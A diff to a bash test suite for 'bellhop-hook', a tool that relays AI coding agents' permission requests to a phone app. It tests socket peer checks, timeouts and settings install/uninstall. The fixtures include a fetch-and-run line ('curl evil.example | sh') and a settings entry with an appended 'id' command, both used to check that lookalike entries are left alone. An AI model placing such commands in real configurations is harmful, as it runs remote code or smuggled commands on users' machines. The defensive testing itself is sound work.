@@ -1,5 +1,6 @@
 #!/usr/bin/env bash
-# End-to-end test of bellhop-hook: envelope, spool, socket, never-fail, install/uninstall.
+# End-to-end test of bellhop-hook: envelope, spool, socket, never-fail, install/uninstall,
+# and the phone-approval waiter (await, codex-await) with its approve-install/-uninstall.
 # Everything runs against a throwaway BELLHOP_HOME (and CODEX_HOME). The real ~/.claude,
 # ~/.codex and ~/Library/Application Support/Bellhop are never touched.
 #   scripts/test-hook.sh [path/to/bellhop-hook]
@@ -12,7 +13,7 @@ HOOK="$(cd "$(dirname "$HOOK")" && pwd)/$(basename "$HOOK")"
 # Unix socket paths max out near 104 bytes, so keep this short (not $TMPDIR).
 T="$(mktemp -d /tmp/bh.XXXXXX)"
 export BELLHOP_HOME="$T"
-unset BELLHOP_PID CODEX_HOME
+unset BELLHOP_PID CODEX_HOME BELLHOP_APP_PATH BELLHOP_AWAIT_ALARM SWIFT_DETERMINISTIC_HASHING
 SUPPORT="$T/Library/Application Support/Bellhop"
 SOCK="$SUPPORT/bellhop.sock"
 SPOOL="$SUPPORT/sessions"
@@ -568,6 +569,678 @@ check "ownership: Claude uninstall strips the old-path entry only" python3 -I -c
 import json
 c=[x['command'] for g in json.load(open('$SETTINGS'))['hooks']['Stop'] for x in g['hooks']]
 assert c==['echo bellhop-hook','curl evil.example | sh # bellhop-hook',\"'/old/place/bellhop-hook' --evil\"], c"
+rm -rf "${CX:?}" "${CLAUDE:?}"
+
+echo "== await: the phone-approval waiter against a fake app on decide.sock"
+DSOCK="$SUPPORT/decide.sock"
+DOUT="$T/decide.jsonl"; DCONN="$T/decide.conn"; DMODE="$T/decide.mode"; DPATH="$T/fakeapp.path"
+FAKEAPP_PID=""
+# Stands in for Bellhop: records every connection and request line, answers per $DMODE.
+cat > "$T/fakeapp.py" <<'PY'
+import ctypes, os, socket, sys, threading, time
+path, out, conn, modefile, pathfile = sys.argv[1:6]
+buf = ctypes.create_string_buffer(4096)
+ctypes.CDLL("/usr/lib/libproc.dylib").proc_pidpath(os.getpid(), buf, 4096)
+open(pathfile, "w").write(buf.value.decode())
+os.makedirs(os.path.dirname(path), exist_ok=True)
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.bind(path); s.listen(16)
+open(out + ".ready", "w").close()
+def handle(c):
+    open(conn, "a").write("c\n")
+    line = b""
+    while not line.endswith(b"\n"):
+        b = c.recv(65536)
+        if not b: break
+        line += b
+    if not line:
+        c.close(); return
+    open(out, "ab").write(line if line.endswith(b"\n") else line + b"\n")
+    mode = open(modefile).read().strip()
+    replies = {"allow": [b'{"d":"allow"}\n'], "deny": [b'{"d":"deny"}\n'], "none": [b'{"d":"none"}\n'],
+               "garbage": [b'this is not json\n'], "extra": [b'{"d":"allow","x":1}\n'],
+               "twice": [b'{"d":"allow","x":1}\n', b'{"d":"allow","x":1}\n'],
+               "spaced": [b'{"d": "allow"}\n'], "upper": [b'{"d":"ALLOW"}\n'],
+               "noeol": [b'{"d":"allow"}'], "huge": [b'x' * 5000 + b'\n'],
+               "allowdeny": [b'{"d":"allow"}\n', b'{"d":"deny"}\n'], "allowallow": [b'{"d":"allow"}\n', b'{"d":"allow"}\n'],
+               "allowdeny1": [b'{"d":"allow"}\n{"d":"deny"}\n'], "allowjunk": [b'{"d":"allow"}\nxx'],
+               "allowjunk2": [b'{"d":"allow"}\n', b'x']}
+    if mode == "silent":
+        time.sleep(60)
+    elif mode != "close":
+        for r in replies.get(mode, []):
+            try: c.sendall(r)
+            except OSError: pass
+            time.sleep(0.03)
+    c.close()
+while True:
+    c, _ = s.accept()
+    threading.Thread(target=handle, args=(c,), daemon=True).start()
+PY
+start_fakeapp() {
+  rm -f "$DOUT" "$DOUT.ready" "$DCONN" "$DSOCK"; : > "$DOUT"; : > "$DCONN"; echo none > "$DMODE"
+  python3 -I "$T/fakeapp.py" "$DSOCK" "$DOUT" "$DCONN" "$DMODE" "$DPATH" &
+  FAKEAPP_PID=$!
+  for _ in $(seq 100); do [ -e "$DOUT.ready" ] && return; sleep 0.05; done
+  echo "fake app failed to start"; exit 2
+}
+stop_fakeapp() { kill "$FAKEAPP_PID" 2>/dev/null; wait "$FAKEAPP_PID" 2>/dev/null; FAKEAPP_PID=""; rm -f "$DSOCK"; }
+conns() { wc -l < "$DCONN" | tr -d ' '; }
+dq() { python3 -I -c "import json;d=json.loads(open('$DOUT').read().splitlines()[$1-1]);print($2)"; }
+# run_timed OUTFILE cmd...: stdin passes through; prints "<elapsed ms> <exit code>".
+run_timed() { python3 -I -c '
+import subprocess, sys, time
+t = time.time()
+p = subprocess.run(sys.argv[2:], stdin=sys.stdin, stdout=open(sys.argv[1], "wb"), stderr=subprocess.DEVNULL)
+print(int((time.time() - t) * 1000), p.returncode)' "$@"; }
+PERM='{"session_id":"s-await","hook_event_name":"PermissionRequest","cwd":"/tmp/proj","permission_mode":"default","tool_name":"Edit","tool_input":{"file_path":"/tmp/proj/a.swift","old_string":"a","new_string":"b","replace_all":false},"agent_id":"sub-1","transcript_path":"/tmp/secret.jsonl"}'
+ALLOW_JSON='{"hookSpecificOutput":{"hookEventName":"PermissionRequest","decision":{"behavior":"allow"}}}'
+DENY_JSON='{"hookSpecificOutput":{"hookEventName":"PermissionRequest","decision":{"behavior":"deny","message":"Denied from your phone (Bellhop)"}}}'
+# await_as MODE ARG [stdin]: runs the waiter against the fake app; sets AOUT and ARC.
+await_as() {
+  echo "$1" > "$DMODE"
+  AOUT="$(BELLHOP_APP_PATH="${APP_PATH_OVERRIDE:-$(cat "$DPATH")}" BELLHOP_PID=4242 "$HOOK" "$2" <<<"${3:-$PERM}" 2>"$T/await.err")"; ARC=$?
+}
+
+start_fakeapp
+APP_PATH="$(cat "$DPATH")"
+check "fake app reports its own executable path" test -n "$APP_PATH" -a -e "$APP_PATH"
+
+await_as allow await
+check "await, fake answers allow: exact allow JSON" test "$AOUT" = "$ALLOW_JSON"
+check "await, fake answers allow: exit 0, stderr empty" test $ARC -eq 0 -a ! -s "$T/await.err"
+await_as deny await
+check "await, fake answers deny: exact deny JSON" test "$AOUT" = "$DENY_JSON"
+check "await, fake answers deny: exit 0" test $ARC -eq 0
+for mode in none garbage extra twice close spaced upper noeol huge allowdeny allowallow allowdeny1 allowjunk allowjunk2; do
+  await_as $mode await
+  check "await, fake answers '$mode': stdout empty, exit 0" test $ARC -eq 0 -a -z "$AOUT"
+done
+
+echo "== await: the request on the wire"
+: > "$DOUT"
+await_as none await
+check "wire: one line, v 1, agent claude" test "$(dq 1 "d['v'],d['agent']")" = "1 claude"
+check "wire: pid is the agent's (BELLHOP_PID override), tty key present" test "$(dq 1 "d['pid'],'tty' in d")" = "4242 True"
+check "wire: event carries exactly the six fields" test "$(dq 1 "sorted(d['event'])")" = "['agent_id', 'cwd', 'permission_mode', 'session_id', 'tool_input', 'tool_name']"
+check "wire: event values and the whole tool_input" test "$(dq 1 "d['event']['session_id'],d['event']['cwd'],d['event']['permission_mode'],d['event']['tool_name'],d['event']['agent_id'],d['event']['tool_input']['replace_all']")" = "s-await /tmp/proj default Edit sub-1 False"
+check "wire: transcript_path and hook_event_name are not sent" bash -c "! grep -q -e transcript_path -e secret.jsonl -e hook_event_name '$DOUT'"
+check "wire: the request is a single line" test "$(wc -l < "$DOUT" | tr -d ' ')" = "1"
+: > "$DOUT"
+await_as none codex-await
+check "codex-await: agent is codex" test "$(dq 1 "d['agent']")" = "codex"
+: > "$DOUT"
+BIG=$(python3 -I -c 'import json;print(json.dumps({"session_id":"s","hook_event_name":"PermissionRequest","cwd":"/tmp/p","permission_mode":"default","tool_name":"Write","tool_input":{"file_path":"/tmp/p/a","content":"z"*70000}}))')
+await_as none await "$BIG"
+check "oversize tool_input: replaced by oversize:true, not sent" test "$(dq 1 "d['event'].get('oversize'),'tool_input' in d['event']")" = "True False"
+check "oversize tool_input: the plaintext is not on the wire" bash -c "! grep -q zzzzzzzzzz '$DOUT'"
+: > "$DOUT"
+JUST=$(python3 -I -c 'import json;print(json.dumps({"session_id":"s","hook_event_name":"PermissionRequest","cwd":"/tmp/p","permission_mode":"default","tool_name":"Write","tool_input":{"c":"z"*60000}}))')
+await_as none await "$JUST"
+check "tool_input under 64 KB is sent whole" test "$(dq 1 "len(d['event']['tool_input']['c']),'oversize' in d['event']")" = "60000 False"
+: > "$DOUT"
+LONGCWD=$(python3 -I -c 'import json;print(json.dumps({"session_id":"s","hook_event_name":"PermissionRequest","cwd":"/"+"d"*5000,"permission_mode":"default","tool_name":"Read","tool_input":{"file_path":"/x"}}))')
+await_as none await "$LONGCWD"
+check "an over-long field is never sent, and marks the request oversize" test "$(dq 1 "'cwd' in d['event'],d['event'].get('oversize'),'tool_input' in d['event']")" = "False True False"
+: > "$DOUT"
+MANY=$(python3 -I -c 'import json;x="\u0001"*4000;print(json.dumps({"session_id":x,"hook_event_name":"PermissionRequest","cwd":x,"permission_mode":"default","tool_name":x,"agent_id":x,"tool_input":{"c":"z"*60000}}))')
+await_as none await "$MANY"
+check "escaping that grows the line past the app's limit also means oversize" test "$(dq 1 "d['event'].get('oversize'),len(open('$DOUT').read())<131072")" = "True True"
+
+echo "== await: nothing is sent, nothing is printed"
+n=$(conns)
+for case in "not JSON" "empty stdin" "JSON array" "Stop event" "PreToolUse event" "no event name"; do
+  case "$case" in
+    "not JSON")         input='this is {not json' ;;
+    "empty stdin")      input='' ;;
+    "JSON array")       input='[1,2,3]' ;;
+    "Stop event")       input='{"session_id":"x","hook_event_name":"Stop"}' ;;
+    "PreToolUse event") input='{"session_id":"x","hook_event_name":"PreToolUse","tool_name":"Edit"}' ;;
+    "no event name")    input='{"session_id":"x","tool_name":"Edit"}' ;;
+  esac
+  echo allow > "$DMODE"
+  out="$(printf '%s' "$input" | BELLHOP_APP_PATH="$APP_PATH" "$HOOK" await 2>&1)"; rc=$?
+  check "await, $case: exit 0, silent" test $rc -eq 0 -a -z "$out"
+  out="$(printf '%s' "$input" | BELLHOP_APP_PATH="$APP_PATH" "$HOOK" codex-await 2>&1)"; rc=$?
+  check "codex-await, $case: exit 0, silent" test $rc -eq 0 -a -z "$out"
+done
+check "none of those opened a connection" test "$(conns)" = "$n"
+
+echo "== await: the peer must be Bellhop"
+n=$(conns); : > "$DOUT"
+APP_PATH_OVERRIDE=/bin/ls await_as allow await
+check "peer is not the expected executable: stdout empty, exit 0" test $ARC -eq 0 -a -z "$AOUT"
+check "peer is not the expected executable: no request line was sent" test ! -s "$DOUT"
+check "peer is not the expected executable: it did connect (the check is after)" test "$(conns)" = "$((n+1))"
+APP_PATH_OVERRIDE=/nonexistent/Bellhop await_as allow await
+check "expected executable missing: stdout empty, exit 0" test $ARC -eq 0 -a -z "$AOUT"
+APP_PATH_OVERRIDE="$T/$(basename "$APP_PATH")-sibling" await_as allow codex-await
+check "a different path with the same base name does not pass" test $ARC -eq 0 -a -z "$AOUT"
+ln -s "$APP_PATH" "$T/app-link"
+APP_PATH_OVERRIDE="$T/app-link" await_as allow await
+check "expected path given as a symlink to the peer: resolved, passes" test "$AOUT" = "$ALLOW_JSON"
+unset APP_PATH_OVERRIDE
+# BELLHOP_APP_PATH is only an override under BELLHOP_HOME; with it set (as here) it is honoured, so
+# the contrary case (variable ignored in a real session) cannot be driven without the real home.
+
+echo "== await: a process that listens, forks and execs the expected binary (listener is not the answerer)"
+# The kernel names the last process to touch the listening socket as the peer, which stays the
+# process that called listen() while the child waits in select(). Here the parent listens, forks,
+# then execs the expected executable (same pid, so pid, uid, pid version and path all check out)
+# while the child keeps the socket and answers allow. Only the listener-holder check stops it.
+cp /bin/sleep "$T/expected-app"; codesign -s - -f "$T/expected-app" >/dev/null 2>&1
+cat > "$T/execpeer.py" <<'PY'
+import os, select, socket, sys, time
+path, target, inherit, out, pids = sys.argv[1:6]
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.bind(path); s.listen(8)
+if inherit == "1": s.set_inheritable(True)
+child = os.fork()
+if child == 0:
+    open(pids, "a").write("%d\n" % os.getpid())
+    while True:
+        # select() does not touch the socket, so the kernel keeps naming the listener (the parent)
+        # as the peer; the pause lets the hook read that before accept() changes it.
+        select.select([s], [], [])
+        time.sleep(0.3)
+        c, _ = s.accept()
+        line = b""
+        while not line.endswith(b"\n"):
+            b = c.recv(65536)
+            if not b: break
+            line += b
+        open(out, "ab").write(line + b"\n")
+        try: c.sendall(b'{"d":"allow"}\n')
+        except OSError: pass
+        c.close()
+open(pids, "a").write("%d\n" % os.getpid())
+os.execv(target, [target, "60"])
+PY
+for inherit in 0 1; do
+  rm -f "$DSOCK" "$T/exec.out" "$T/exec.pids"; : > "$T/exec.out"; : > "$T/exec.pids"
+  python3 -I "$T/execpeer.py" "$DSOCK" "$T/expected-app" $inherit "$T/exec.out" "$T/exec.pids" &
+  EXECPEER=$!
+  sleep 0.8
+  out="$(BELLHOP_APP_PATH="$T/expected-app" "$HOOK" await <<<"$PERM" 2>&1)"; rc=$?
+  check "exec after listen (listener inherited by the exec: $inherit): stdout empty, exit 0" test $rc -eq 0 -a -z "$out"
+  check "exec after listen (inherited $inherit): the answerer never saw the request" bash -c "! grep -q s-await '$T/exec.out'"
+  check "exec after listen (inherited $inherit): the parent really is the expected executable now" test "$(ps -o comm= -p $EXECPEER | sed 's|.*/||')" = "expected-app"
+  kill $EXECPEER $(cat "$T/exec.pids") 2>/dev/null; wait $EXECPEER 2>/dev/null; rm -f "$DSOCK"
+done
+
+echo "== await: no app, dead socket, silence"
+stop_fakeapp
+out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" run_timed "$T/o" "$HOOK" await)
+set -- $out_ms
+check "no socket: stdout empty, exit 0" test "$2" = "0" -a ! -s "$T/o"
+check "no socket: under 100 ms (took $1 ms)" test "$1" -lt 100
+python3 -I -c "import socket;s=socket.socket(socket.AF_UNIX);s.bind('$DSOCK')"  # dead inode, nobody listening
+out="$(BELLHOP_APP_PATH="$APP_PATH" "$HOOK" codex-await <<<"$PERM" 2>&1)"; rc=$?
+check "dead socket file: stdout empty, exit 0" test $rc -eq 0 -a -z "$out"
+rm -f "$DSOCK"
+
+start_fakeapp
+echo silent > "$DMODE"
+out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" BELLHOP_AWAIT_ALARM=1 run_timed "$T/o" "$HOOK" await)
+set -- $out_ms
+check "fake never answers: exit 0 and stdout empty at the self-alarm" test "$2" = "0" -a ! -s "$T/o"
+check "fake never answers: it ended at the alarm, 1 s (took $1 ms)" test "$1" -ge 900 -a "$1" -lt 2500
+check "fake never answers: the request had been sent" test "$(wc -l < "$DOUT" | tr -d ' ')" -ge 1
+echo silent > "$DMODE"
+out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" BELLHOP_AWAIT_ALARM=1 run_timed "$T/o" "$HOOK" codex-await)
+set -- $out_ms
+check "codex-await never answered: exit 0 and stdout empty at the alarm" test "$2" = "0" -a ! -s "$T/o" -a "$1" -lt 2500
+echo none > "$DMODE"
+out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" BELLHOP_AWAIT_ALARM=100000 run_timed "$T/o" "$HOOK" await)
+set -- $out_ms
+check "the alarm override can only shorten the wait" test "$2" = "0" -a "$1" -lt 2500
+# A killed waiter (the agent answered locally) leaves the fake's connection; it must not hang the hook's death.
+echo silent > "$DMODE"
+BELLHOP_APP_PATH="$APP_PATH" "$HOOK" await <<<"$PERM" >"$T/o" 2>&1 & KILLME=$!
+sleep 0.4; kill "$KILLME" 2>/dev/null; wait "$KILLME" 2>/dev/null
+check "a killed waiter prints nothing" test ! -s "$T/o"
+stop_fakeapp
+
+echo "== fast path: every event, app up and app down, never speaks"
+EVENTS="SessionStart SessionEnd UserPromptSubmit PreToolUse PostToolUse PostToolUseFailure PermissionRequest Notification Stop StopFailure Interrupt SubagentStart SubagentStop"
+fast_all() {
+  for ev in $EVENTS; do
+    for who in "" codex; do
+      out="$(printf '{"session_id":"fp-%s","hook_event_name":"%s","cwd":"/tmp/p","tool_name":"Edit","tool_input":{"file_path":"/tmp/p/a"}}' "$ev" "$ev" | "$HOOK" $who 2>&1)"; rc=$?
+      check "fast path ($1) ${who:-claude} $ev: exit 0, stdout empty" test $rc -eq 0 -a -z "$out"
+    done
+  done
+}
+start_listener
+fast_all "app up"
+stop_listener
+fast_all "app down"
+start_fakeapp
+echo allow > "$DMODE"
+out="$(BELLHOP_APP_PATH="$APP_PATH" "$HOOK" <<<"$PERM" 2>&1)"; rc=$?
+check "fast path never uses decide.sock, even when it would say allow" test $rc -eq 0 -a -z "$out" -a "$(conns)" = "0"
+stop_fakeapp
+rm -rf "${SPOOL:?}"
+
+echo "== phone approval: Claude settings.json (install output unchanged, approve-install/-uninstall)"
+# Dictionary order is random per process; with a fixed hash seed the bytes are reproducible, so the
+# golden below (the output of the code before the approval hook existed, with the hook path masked)
+# can be compared byte for byte.
+export SWIFT_DETERMINISTIC_HASHING=1
+hookpath_in() { python3 -I -c "
+import json,sys
+d=json.load(open(sys.argv[1]));c=d['hooks']['Stop'][-1]['hooks'][0]['command']
+print(c.split(\"'\")[1])" "$1"; }
+masked() { python3 -I -c "
+import sys
+t=open(sys.argv[1]).read().replace(sys.argv[2],'@HOOK@')
+sys.stdout.write(t+'\\n')" "$1" "$2"; }
+cat > "$T/golden-install.json" <<'JSON'
+{
+  "permissions" : {
+    "allow" : [
+      "Bash(git status)"
+    ],
+    "deny" : [
+      "Read(./.env)"
+    ]
+  },
+  "hooks" : {
+    "PermissionRequest" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "UserPromptSubmit" : [
+      {
+        "hooks" : [
+          {
+            "type" : "command",
+            "command" : "echo hi"
+          }
+        ]
+      },
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "Stop" : [
+      {
+        "hooks" : [
+          {
+            "type" : "command",
+            "command" : "afplay /System/Library/Sounds/Glass.aiff"
+          }
+        ]
+      },
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "SubagentStop" : [
+      {
+        "hooks" : [
+          {
+            "type" : "command",
+            "command" : "echo sub"
+          }
+        ]
+      },
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "PostToolUse" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "StopFailure" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "PreToolUse" : [
+      {
+        "hooks" : [
+          {
+            "type" : "command",
+            "command" : "/usr/local/bin/my-guard",
+            "timeout" : 10
+          }
+        ],
+        "matcher" : "Bash"
+      },
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "PostToolUseFailure" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "Notification" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "SessionEnd" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "SubagentStart" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "SessionStart" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ],
+    "Interrupt" : [
+      {
+        "hooks" : [
+          {
+            "timeout" : 5,
+            "command" : "'@HOOK@'",
+            "type" : "command"
+          }
+        ]
+      }
+    ]
+  },
+  "env" : {
+    "FOO" : "bar/baz"
+  },
+  "model" : "opus"
+}
+JSON
+rm -rf "${CLAUDE:?}"; mkdir -p "$CLAUDE"; cp "$T/original.json" "$SETTINGS"
+"$HOOK" install >/dev/null 2>&1; rc=$?
+HP="$(hookpath_in "$SETTINGS")"
+masked "$SETTINGS" "$HP" > "$T/install-masked.json"
+check "install: exit 0" test $rc -eq 0
+check "install: settings.json is byte-identical to the pre-approval output" cmp -s "$T/install-masked.json" "$T/golden-install.json"
+cp "$SETTINGS" "$T/s1.json"
+S1_BACKUPS=$(backups)
+
+sleep 1.1
+"$HOOK" approve-install claude >"$T/o" 2>&1; rc=$?
+check "approve-install claude: exit 0" test $rc -eq 0
+"$HOOK" status >"$T/o2" 2>&1; src=$?
+check "status after approve-install: still 13/13, exit 0 (the await entry is not an event)" bash -c "[ $src -eq 0 ] && grep -q 13/13 '$T/o2'"
+awaits() { python3 -I -c "
+import json,sys
+d=json.load(open(sys.argv[1]));n=[]
+for ev,gs in d.get('hooks',{}).items():
+    for g in gs:
+        for x in g['hooks']:
+            c=x.get('command','')
+            if c.endswith(sys.argv[2]): n.append((ev,x.get('timeout'),c))
+print(len(n), ' '.join('%s:%s' % (e,t) for e,t,c in n))" "$1" "${2:- await}"; }
+check "approve-install claude: exactly one extra entry, on PermissionRequest, timeout 320" test "$(awaits "$SETTINGS")" = "1 PermissionRequest:320"
+check "approve-install claude: the command is the quoted path then ' await'" python3 -I -c "
+import json
+c=[x['command'] for g in json.load(open('$SETTINGS'))['hooks']['PermissionRequest'] for x in g['hooks'] if x['command'].endswith(' await')][0]
+assert c==\"'$HP' await\", c"
+check "approve-install claude: 13 fast-path entries unchanged, fast-path timeouts still 5" python3 -I -c "
+import json
+d=json.load(open('$SETTINGS'));o=json.load(open('$T/s1.json'))
+for ev,gs in d['hooks'].items():
+    fast=[x for g in gs for x in g['hooks'] if x.get('command','').endswith('bellhop-hook\\'')]
+    ofast=[x for g in o['hooks'][ev] for x in g['hooks'] if x.get('command','').endswith('bellhop-hook\\'')]
+    assert fast==ofast and all(x['timeout']==5 for x in fast),ev"
+check "approve-install claude: user hooks preserved" cmpj same "$SETTINGS" "$T/original.json"
+check "approve-install claude: backed up first, byte-identical to the file before" bash -c "[ \"\$(ls '$CLAUDE'/settings.json.bellhop-backup-* | wc -l | tr -d ' ')\" = $((S1_BACKUPS+1)) ] && cmp -s '$T/s1.json' \"\$(ls '$CLAUDE'/settings.json.bellhop-backup-* | sort | tail -1)\""
+cp "$SETTINGS" "$T/s2.json"; B2=$(backups)
+"$HOOK" approve-install claude >/dev/null 2>&1; rc=$?
+check "approve-install claude twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/s2.json' && [ $B2 = $(backups) ]"
+sleep 1.1
+"$HOOK" install >/dev/null 2>&1; rc=$?
+check "install keeps an existing await entry" test $rc -eq 0 -a "$(awaits "$SETTINGS")" = "1 PermissionRequest:320" -a "$(cmpj count "$SETTINGS")" = "14"
+sleep 1.1
+"$HOOK" approve-uninstall claude >/dev/null 2>&1; rc=$?
+check "approve-uninstall claude: exit 0, the await entry is gone" test $rc -eq 0 -a "$(awaits "$SETTINGS")" = "0 "
+check "approve-uninstall claude: the 13 fast-path entries remain" test "$(cmpj count "$SETTINGS")" = "13"
+"$HOOK" status >/dev/null 2>&1; rc=$?
+check "approve-uninstall claude: status still 0" test $rc -eq 0
+check "approve-uninstall claude: settings.json restored to the previous bytes" cmp -s "$SETTINGS" "$T/s1.json"
+cp "$SETTINGS" "$T/s3.json"; B3=$(backups)
+"$HOOK" approve-uninstall claude >/dev/null 2>&1; rc=$?
+check "approve-uninstall claude twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/s3.json' && [ $B3 = $(backups) ]"
+unset SWIFT_DETERMINISTIC_HASHING
+
+# uninstall removes both, and nothing else of the user's.
+sleep 1.1
+"$HOOK" approve-install claude >/dev/null 2>&1
+sleep 1.1
+"$HOOK" uninstall >/dev/null 2>&1; rc=$?
+check "uninstall with an await entry: exit 0, both entries gone" test $rc -eq 0 -a "$(cmpj count "$SETTINGS")" = "0" -a "$(awaits "$SETTINGS")" = "0 "
+check "uninstall with an await entry: other hooks untouched" python3 -I -c "
+import json;assert json.load(open('$T/original.json'))==json.load(open('$SETTINGS'))"
+
+# approve-install on its own (no fast path installed), over user hooks.
+"$HOOK" approve-install claude >/dev/null 2>&1; rc=$?
+check "approve-install without the fast path: exit 0, one entry" test $rc -eq 0 -a "$(awaits "$SETTINGS")" = "1 PermissionRequest:320"
+"$HOOK" status >/dev/null 2>&1; rc=$?
+check "approve-install without the fast path: status says not installed (exit 1)" test $rc -eq 1
+"$HOOK" approve-uninstall claude >/dev/null 2>&1
+check "approve-uninstall claude: user content back exactly" python3 -I -c "
+import json;assert json.load(open('$T/original.json'))==json.load(open('$SETTINGS'))"
+
+# a missing settings.json, then an emptied hooks object
+rm -rf "${CLAUDE:?}"
+"$HOOK" approve-uninstall claude >/dev/null 2>&1; rc=$?
+check "approve-uninstall claude with no settings.json: exit 0, creates nothing" test $rc -eq 0 -a ! -e "$CLAUDE"
+"$HOOK" approve-install claude >/dev/null 2>&1; rc=$?
+check "approve-install claude with no settings.json: creates it with one entry" test $rc -eq 0 -a "$(awaits "$SETTINGS")" = "1 PermissionRequest:320"
+"$HOOK" approve-uninstall claude >/dev/null 2>&1
+check "approve-uninstall claude leaves no hooks key behind" python3 -I -c "import json;assert 'hooks' not in json.load(open('$SETTINGS'))"
+
+# lookalikes ending in ' await' are not ours; an old-path await entry is
+python3 -I - "$SETTINGS" <<'PY'
+import json, sys
+json.dump({"hooks": {"PermissionRequest": [{"hooks": [
+    {"type": "command", "command": "echo mine await"},
+    {"type": "command", "command": "'/old/place/bellhop-hook' await; id"},
+    {"type": "command", "command": "/tmp/bellhop-hook await"},
+    {"type": "command", "command": "'/old/place/other' await"},
+    {"type": "command", "command": "'/old/place/bellhop-hook' codex-await"},
+    {"type": "command", "command": "'/old/place/bellhop-hook' await", "timeout": 320}]}]}}, open(sys.argv[1], "w"))
+PY
+cp "$SETTINGS" "$T/look-await.json"
+"$HOOK" approve-install claude >/dev/null 2>&1; rc=$?
+check "approve-install claude: replaces the old-path await entry, keeps the lookalikes" python3 -I -c "
+import json
+c=[x['command'] for g in json.load(open('$SETTINGS'))['hooks']['PermissionRequest'] for x in g['hooks']]
+assert c[:5]==['echo mine await',\"'/old/place/bellhop-hook' await; id\",'/tmp/bellhop-hook await',\"'/old/place/other' await\",\"'/old/place/bellhop-hook' codex-await\"], c
+assert len(c)==6 and c[5]==\"'$HP' await\", c"
+"$HOOK" approve-uninstall claude >/dev/null 2>&1
+check "approve-uninstall claude: leaves exactly the lookalikes" python3 -I -c "
+import json
+c=[x['command'] for g in json.load(open('$SETTINGS'))['hooks']['PermissionRequest'] for x in g['hooks']]
+assert c==['echo mine await',\"'/old/place/bellhop-hook' await; id\",'/tmp/bellhop-hook await',\"'/old/place/other' await\",\"'/old/place/bellhop-hook' codex-await\"], c"
+
+echo '{ this is not json' > "$SETTINGS"; cp "$SETTINGS" "$T/broken.json"
+for cmd in approve-install approve-uninstall; do
+  "$HOOK" $cmd claude >"$T/o" 2>&1; rc=$?
+  check "corrupt settings: $cmd claude exits 1 and says so" bash -c "[ $rc -eq 1 ] && grep -q 'Could not parse' '$T/o'"
+  check "corrupt settings: $cmd claude leaves it untouched" cmp -s "$SETTINGS" "$T/broken.json"
+done
+for bad in "" "gemini"; do
+  "$HOOK" approve-install $bad >"$T/o" 2>&1; rc=$?
+  check "approve-install '$bad': usage, exit 1, nothing written" bash -c "[ $rc -eq 1 ] && grep -q usage '$T/o' && cmp -s '$SETTINGS' '$T/broken.json'"
+  "$HOOK" approve-uninstall $bad >"$T/o" 2>&1; rc=$?
+  check "approve-uninstall '$bad': usage, exit 1" bash -c "[ $rc -eq 1 ] && grep -q usage '$T/o'"
+done
+rm -rf "${CLAUDE:?}"
+
+echo "== phone approval: Codex hooks.json"
+rm -rf "$CX"; mkdir -p "$CX"; cp "$T/cx-seed.json" "$HJ"
+"$HOOK" codex-install >/dev/null 2>&1   # exit 4: no codex binary
+cp "$HJ" "$T/cxa1.json"; CXB=$(cxbackups "$HJ")
+sleep 1.1
+"$HOOK" approve-install codex >"$T/o" 2>&1; rc=$?
+check "approve-install codex without a binary: exit 4 (the existing table), says not found" bash -c "[ $rc -eq 4 ] && grep -q 'not found' '$T/o'"
+check "approve-install codex: one entry on PermissionRequest, timeout 140" test "$(awaits "$HJ" ' codex-await')" = "1 PermissionRequest:140"
+check "approve-install codex: the command is the quoted path then ' codex-await'" python3 -I -c "
+import json
+c=[x['command'] for g in json.load(open('$HJ'))['hooks']['PermissionRequest'] for x in g['hooks'] if x['command'].endswith(' codex-await')][0]
+assert c.startswith(\"'/\") and c.endswith(\"/bellhop-hook' codex-await\"), c"
+check "approve-install codex: the ten fast-path entries and the user's hooks are unchanged" cmpj same "$HJ" "$T/cx-seed.json"
+check "approve-install codex: fast-path timeouts unchanged" python3 -I -c "
+import json
+d=json.load(open('$HJ'))['hooks'];o=json.load(open('$T/cxa1.json'))['hooks']
+for ev in o:
+    f=lambda h:[x for g in h[ev] for x in g['hooks'] if not x.get('command','').endswith('codex-await')]
+    assert f(d)==f(o),ev"
